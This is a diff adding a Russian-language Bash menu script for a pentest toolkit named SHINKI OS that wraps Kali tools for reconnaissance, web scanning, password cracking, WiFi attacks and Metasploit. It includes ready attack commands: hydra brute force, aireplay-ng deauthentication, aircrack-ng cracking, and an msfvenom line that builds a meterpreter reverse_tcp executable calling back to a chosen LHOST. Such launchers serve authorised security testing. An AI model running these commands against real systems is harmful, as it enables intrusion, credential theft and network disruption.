@@ -1,0 +1,382 @@
+#!/usr/bin/env bash
+# SHINKI OS — подменю разделов
+
+# ===========================================================================
+# 1. РАЗВЕДКА
+# ===========================================================================
+menu_recon() {
+    while true; do
+        clear_top
+        printf ' МЕНЮ -> %bРАЗВЕДКА%b\n' "$C_GREEN" "$C_RESET"
+        hr
+        printf ' 1)  ping           — проверка доступности\n'
+        printf ' 2)  whois          — регистрационные данные домена\n'
+        printf ' 3)  dig            — DNS-записи\n'
+        printf ' 4)  host / dnsrecon— разведка DNS\n'
+        printf ' 5)  traceroute     — маршрут до цели\n'
+        printf ' 6)  nmap -sV       — быстрый скан с версиями\n'
+        printf ' 7)  nmap -A        — агрессивный скан (ОС+версии)\n'
+        printf ' 8)  nmap -p-       — скан всех портов\n'
+        printf ' 9)  whatweb        — определение веб-стека\n'
+        printf ' 10) theHarvester   — сбор e-mail/поддоменов\n'
+        hr
+        printf ' 0)  Назад\n'
+        read -r -p "Выбор: " c || break
+        case "$c" in
+            1) t=$(read_target); run_tool ping -c 4 "$t" ;;
+            2) t=$(read_target); run_tool whois "$t" ;;
+            3) d=$(read_target); run_tool dig any "$d" ;;
+            4)
+                d=$(read_target)
+                if command -v dnsrecon >/dev/null 2>&1; then run_tool dnsrecon -d "$d"
+                else run_tool host "$d"; fi ;;
+            5) t=$(read_target); run_tool traceroute -m 20 "$t" ;;
+            6) t=$(read_target); run_tool nmap -sV "$t" ;;
+            7) t=$(read_target); run_tool nmap -A "$t" ;;
+            8) t=$(read_target); run_tool nmap -p- "$t" ;;
+            9) t=$(read_target); run_tool whatweb "$t" ;;
+            10) d=$(read_target); run_tool theHarvester -d "$d" -b all ;;
+            0) return ;;
+            *) warn "Неизвестный пункт" ;;
+        esac
+        [[ "$c" != "0" ]] && log_report "[recon] ${c}"
+    done
+}
+
+# ===========================================================================
+# 2. ВЕБ-ТЕСТЫ
+# ===========================================================================
+menu_web() {
+    while true; do
+        clear_top
+        printf ' МЕНЮ -> %bВЕБ-ТЕСТЫ%b\n' "$C_GREEN" "$C_RESET"
+        hr
+        printf ' 1)  curl          — быстрая проверка заголовков\n'
+        printf ' 2)  httpx         — информация об HTTP-сервисах\n'
+        printf ' 3)  nikto         — скан уязвимостей сервера\n'
+        printf ' 4)  gobuster/dirb — перебор директорий\n'
+        printf ' 5)  sqlmap        — тест на SQL-инъекции\n'
+        printf ' 6)  wpscan        — аудит WordPress\n'
+        printf ' 7)  nuclei        — шаблонный скан\n'
+        printf ' 8)  nmap http     — NSE-скрипты для HTTP\n'
+        hr
+        printf ' 0)  Назад\n'
+        read -r -p "Выбор: " c || break
+        case "$c" in
+            1) u=$(read_target); run_tool curl -I "$u" ;;
+            2) u=$(read_target); run_tool httpx -u "$u" ;;
+            3) u=$(read_target); run_tool nikto -h "$u" ;;
+            4)
+                u=$(read_target)
+                if command -v gobuster >/dev/null 2>&1; then
+                    run_tool gobuster dir -u "$u" -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt
+                else
+                    run_tool dirb "$u"
+                fi ;;
+            5) u=$(read_target); run_tool sqlmap -u "$u" --batch ;;
+            6) u=$(read_target); run_tool wpscan --url "$u" ;;
+            7) u=$(read_target); run_tool nuclei -u "$u" ;;
+            8) t=$(read_target); run_tool nmap -p 80,443 --script=http-enum,http-headers "$t" ;;
+            0) return ;;
+            *) warn "Неизвестный пункт" ;;
+        esac
+        [[ "$c" != "0" ]] && log_report "[web] ${c}"
+    done
+}
+
+# ===========================================================================
+# 3. ПАРОЛИ И ХЕШИ
+# ===========================================================================
+menu_pass() {
+    while true; do
+        clear_top
+        printf ' МЕНЮ -> %bПАРОЛИ И ХЕШИ%b\n' "$C_GREEN" "$C_RESET"
+        hr
+        printf ' 1)  hash-analyze   — попытка определить тип хеша\n'
+        printf ' 2)  hashcat        — взлом хеша на GPU (маска/словарь)\n'
+        printf ' 3)  john           — взлом хеша (автоопределение)\n'
+        printf ' 4)  hydra          — перебор на логин-форме/SSH\n'
+        printf ' 5)  crunch         — генерация словаря\n'
+        printf ' 6)  cewl           — словарь из сайта цели\n'
+        printf ' 7)  rockyou        — путь к стандартному словарю\n'
+        printf ' 8)  zip2john       — хеш из защищённого архива\n'
+        hr
+        printf ' 0)  Назад\n'
+        read -r -p "Выбор: " c || break
+        case "$c" in
+            1)
+                read -r -p "Хеш/файл: " h
+                python3 "$LIB_DIR/hash_id.py" "$h" 2>/dev/null || warn "Нужен python3 + файл lib/hash_id.py"
+                pause ;;
+            2)
+                read -r -p "Файл с хешами: " hf
+                read -r -p "Wordlist (Enter = rockyou): " wl
+                wl="${wl:-/usr/share/wordlists/rockyou.txt.gz}"
+                run_tool hashcat -m 0 -a 0 "$hf" "$wl" ;;
+            3)
+                read -r -p "Файл с хешем: " hf
+                run_tool john "$hf" ;;
+            4)
+                t=$(read_target)
+                read -r -p "Сервис (ssh/ftp/http-post-form): " svc
+                read -r -p "Пользователь: " user
+                read -r -p "Wordlist: " wl
+                wl="${wl:-/usr/share/wordlists/rockyou.txt}"
+                run_tool hydra -l "$user" -P "$wl" "$t" "$svc" ;;
+            5)
+                read -r -p "Минимум: " mn; mn="${mn:-1}"
+                read -r -p "Максимум: " mx; mx="${mx:-8}"
+                read -r -p "Набор (abc / 0123 / charset): " cs
+                cs="${cs:-abcdefghijklmnopqrstuvwxyz}"
+                read -r -p "Файл вывода: " out
+                run_tool crunch "$mn" "$mx" "$cs" -o "$out" ;;
+            6)
+                u=$(read_target)
+                read -r -p "Мин. длина слова: " l; l="${l:-4}"
+                run_tool cewl -m "$l" "$u" ;;
+            7)
+                if [[ -f /usr/share/wordlists/rockyou.txt ]]; then
+                    info "rockyou есть: /usr/share/wordlists/rockyou.txt"
+                elif [[ -f /usr/share/wordlists/rockyou.txt.gz ]]; then
+                    warn "rockyou сжат. Распаковать:  sudo gunzip /usr/share/wordlists/rockyou.txt.gz"
+                else
+                    warn "rockyou не найден. Установка: sudo apt install wordlists"
+                fi
+                pause ;;
+            8)
+                read -r -p "Путь к .zip: " zf
+                run_tool zip2john "$zf" ;;
+            0) return ;;
+            *) warn "Неизвестный пункт" ;;
+        esac
+        [[ "$c" != "0" ]] && log_report "[pass] ${c}"
+    done
+}
+
+# ===========================================================================
+# 4. WIFI  (требует прав root)
+# ===========================================================================
+menu_wifi() {
+    while true; do
+        clear_top
+        printf ' МЕНЮ -> %bWIFI%b\n' "$C_GREEN" "$C_RESET"
+        hr
+        printf '%bТолько для сетей, к которым у вас есть разрешение!%b\n' "$C_YELLOW" "$C_RESET"
+        hr
+        printf ' 1)  iwconfig / iwlist — список интерфейсов\n'
+        printf ' 2)  airmon-ng start   — включить режим монитора\n'
+        printf ' 3)  airodump-ng       — захват сетей поблизости\n'
+        printf ' 4)  airodump-ng -w    — захват на конкретный канал\n'
+        printf ' 5)  aireplay-ng       — деаутентификация клиента\n'
+        printf ' 6)  aircrack-ng       — взлом WPA/WEP из .cap\n'
+        printf ' 7)  wifite            — авто-взлом в один запуск\n'
+        printf ' 8)  airmon-ng stop    — выключить режим монитора\n'
+        hr
+        printf ' 0)  Назад\n'
+        read -r -p "Выбор: " c || break
+        case "$c" in
+            1) run_tool iwconfig ;;
+            2) need_root || continue; read -r -p "Интерфейс (напр. wlan0): " iface; run_tool airmon-ng start "$iface" ;;
+            3) need_root || continue; run_tool airodump-ng --band abg wlan0mon ;;
+            4)
+                need_root || continue
+                read -r -p "Интерфейс (напр. wlan0mon): " iface
+                read -r -p "Канал: " chan
+                read -r -p "Имя файла захвата: " f
+                run_tool airodump-ng -c "$chan" -w "$f" "$iface" ;;
+            5)
+                need_root || continue
+                read -r -p "Интерфейс: " iface
+                read -r -p "BSSID цели: " bssid
+                read -r -p "Клиент (или broadcast): " st
+                st="${st:-FF:FF:FF:FF:FF:FF}"
+                run_tool aireplay-ng -0 3 -a "$bssid" -c "$st" "$iface" ;;
+            6)
+                need_root || continue
+                read -r -p "Путь к .cap: " cap
+                read -r -p "Wordlist: " wl
+                wl="${wl:-/usr/share/wordlists/rockyou.txt}"
+                run_tool aircrack-ng -w "$wl" "$cap" ;;
+            7) need_root || continue; run_tool wifite ;;
+            8) need_root || continue; read -r -p "Интерфейс: " iface; run_tool airmon-ng stop "$iface" ;;
+            0) return ;;
+            *) warn "Неизвестный пункт" ;;
+        esac
+        [[ "$c" != "0" ]] && log_report "[wifi] ${c}"
+    done
+}
+
+# ===========================================================================
+# 5. ЭКСПЛУАТАЦИЯ
+# ===========================================================================
+menu_exploit() {
+    while true; do
+        clear_top
+        printf ' МЕНЮ -> %bЭКСПЛУАТАЦИЯ%b\n' "$C_GREEN" "$C_RESET"
+        hr
+        printf '%bТолько в рамках авторизованных тестов!%b\n' "$C_YELLOW" "$C_RESET"
+        hr
+        printf ' 1)  searchsploit  — поиск готовых эксплойтов\n'
+        printf ' 2)  msfconsole    — запуск Metasploit\n'
+        printf ' 3)  msfvenom      — генерация payload\n'
+        printf ' 4)  setoolkit     — Social Engineering Toolkit\n'
+        printf ' 5)  metasploit aux — вспомогательные модули\n'
+        hr
+        printf ' 0)  Назад\n'
+        read -r -p "Выбор: " c || break
+        case "$c" in
+            1) read -r -p "Запрос (напр. apache 2.4.49): " q; run_tool searchsploit "$q" ;;
+            2) need_root || continue; run_tool msfconsole ;;
+            3)
+                read -r -p "Платформа (windows/linux): " w; w="${w:-linux}"
+                read -r -p "Архитектура (x64/x86): " a; a="${a:-x64}"
+                read -r -p "LHOST: " lh; lh="${lh:-127.0.0.1}"
+                read -r -p "LPORT: " lp; lp="${lp:-4444}"
+                run_tool msfvenom -p "${w}/${a}/meterpreter/reverse_tcp" LHOST="$lh" LPORT="$lp" -f exe -o "/tmp/payload_${w}_${a}.exe" ;;
+            4) need_root || continue; run_tool setoolkit ;;
+            5) need_root || continue; run_tool msfconsole -q -x "show auxiliary" ;;
+            0) return ;;
+            *) warn "Неизвестный пункт" ;;
+        esac
+        [[ "$c" != "0" ]] && log_report "[exploit] ${c}"
+    done
+}
+
+# ===========================================================================
+# 6. ЗАМЕТКИ / ОТЧЁТ
+# ===========================================================================
+menu_notes() {
+    while true; do
+        clear_top
+        printf ' МЕНЮ -> %bЗАМЕТКИ / ОТЧЁТ%b\n' "$C_GREEN" "$C_RESET"
+        hr
+        printf ' 1)  Список целей\n'
+        printf ' 2)  Добавить цель\n'
+        printf ' 3)  Новая заметка\n'
+        printf ' 4)  Смотреть заметки\n'
+        printf ' 5)  Редактировать отчёт\n'
+        printf ' 6)  Смотреть отчёт\n'
+        hr
+        printf ' 0)  Назад\n'
+        read -r -p "Выбор: " c || break
+        case "$c" in
+            1)
+                if [[ -s "$TARGETS_FILE" ]]; then cat -n "$TARGETS_FILE";
+                else warn "Целей пока нет"; fi
+                pause ;;
+            2)
+                read -r -p "Цель: " t
+                printf '%s\n' "$t" >> "$TARGETS_FILE"
+                ok "Цель добавлена: $t" ;;
+            3)
+                read -r -p "Имя заметки (без пробелов): " n
+                n="${n:-note_$(date +%H%M%S)}"
+                f="$NOTES_DIR/$n.txt"
+                printf '%s\n' "# $n — $(date '+%Y-%m-%d %H:%M')" > "$f"
+                ${EDITOR:-nano} "$f"
+                ok "Заметка создана: $f" ;;
+            4)
+                echo "--- Заметки в $NOTES_DIR ---"
+                for f in "$NOTES_DIR"/*.txt; do
+                    [[ -f "$f" ]] && echo "  $(basename "$f")  [$(wc -l < "$f") строк]"
+                done
+                read -r -p "Открыть какую (Enter = пропустить)? " n
+                [[ -n "$n" ]] && [[ -f "$NOTES_DIR/$n.txt" ]] && ${EDITOR:-nano} "$NOTES_DIR/$n.txt" ;;
+            5) ${EDITOR:-nano} "$REPORT_FILE" ;;
+            6)
+                if [[ -s "$REPORT_FILE" ]]; then cat "$REPORT_FILE"; else warn "Отчёт пуст"; fi
+                pause ;;
+            0) return ;;
+            *) warn "Неизвестный пункт" ;;
+        esac
+    done
+}
+
+# ===========================================================================
+# 7. ПРОВЕРКА ИНСТРУМЕНТОВ
+# ===========================================================================
+KEY_TOOLS=(nmap whois dig host traceroute curl whatweb nikto sqlmap gobuster dirb wpscan nuclei hydra john hashcat crunch cewl aircrack-ng airmon-ng airodump-ng msfconsole searchsploit msfvenom setoolkit wifite iwconfig httpx dnsrecon theHarvester)
+
+menu_checks() {
+    clear_top
+    printf ' МЕНЮ -> %bПРОВЕРКА ИНСТРУМЕНТОВ%b\n' "$C_GREEN" "$C_RESET"
+    hr
+    printf '%b  УСТАНОВЛЕНО    ИНСТРУМЕНТ%b\n' "$C_DIM" "$C_RESET"
+    local present=0 missing=0 t
+    for t in "${KEY_TOOLS[@]}"; do
+        if command -v "$t" >/dev/null 2>&1; then
+            printf ' [%b✓%b] %-20s\n' "$C_GREEN" "$C_RESET" "$t"
+            ((present++))
+        else
+            printf ' [%bx%b] %-20s\n' "$C_RED" "$C_RESET" "$t"
+            ((missing++))
+        fi
+    done
+    hr
+    printf ' Установлено: %b%d%b   Отсутствует: %b%d%b\n' "$C_GREEN" "$present" "$C_RESET" "$C_RED" "$missing" "$C_RESET"
+    if (( missing > 0 )); then
+        printf '%bГрупповая установка отсутствующих:  sudo apt update && sudo apt install -y kali-linux-headless%b\n' "$C_DIM" "$C_RESET"
+    fi
+    pause
+}
+
+# ===========================================================================
+# 8. КАТАЛОГ ИНСТРУМЕНТОВ
+# ===========================================================================
+menu_catalog() {
+    local catfile="$DATA_DIR/catalog.txt"
+    if [[ ! -f "$catfile" ]]; then
+        err "Каталог не найден: $catfile"
+        pause
+        return
+    fi
+    while true; do
+        clear_top
+        printf ' МЕНЮ -> %bКАТАЛОГ ИНСТРУМЕНТОВ%b (все Kali)\n' "$C_GREEN" "$C_RESET"
+        hr
+        local cats
+        cats=$(cut -d'|' -f1 "$catfile" | sort -u)
+        local i=1
+        declare -A __cat_map
+        while IFS= read -r ct; do
+            [[ -z "$ct" ]] && continue
+            printf ' %d)  %s\n' "$i" "$ct"
+            __cat_map[$i]="$ct"
+            ((i++))
+        done <<< "$cats"
+        hr
+        printf ' 0)  Назад\n'
+        read -r -p "Выбор категории: " c || break
+        if [[ "$c" == "0" ]]; then return; fi
+        local sel="${__cat_map[$c]:-}"
+        if [[ -z "$sel" ]]; then warn "Неизвестный пункт"; continue; fi
+        clear_top
+        printf ' КАТЕГОРИЯ: %b%s%b\n' "$C_CYAN" "$sel" "$C_RESET"
+        hr
+        local tool desc installed
+        while IFS='|' read -r _cat tool desc; do
+            [[ "$_cat" == "$sel" ]] || continue
+            if command -v "$tool" >/dev/null 2>&1; then
+                installed="[%b✓%b]"
+            else
+                installed="[%bx%b]"
+            fi
+            printf ' %b  %-18s%b %s\n' "$installed" "$tool" "$C_DIM" "$desc"
+        done < "$catfile"
+        hr
+        pause
+    done
+}
+
+# ===========================================================================
+# 9. СБРОС АВТОРИЗАЦИИ
+# ===========================================================================
+reset_auth() {
+    rm -f "$AUTH_FILE"
+    # Пересоздаём состояние, хеши остаются без изменений
+    init_state
+    clear
+    warn "Авторизация сброшена. При следующем запуске будет запрошен новый пароль."
+    pause
+    exit 0
+}
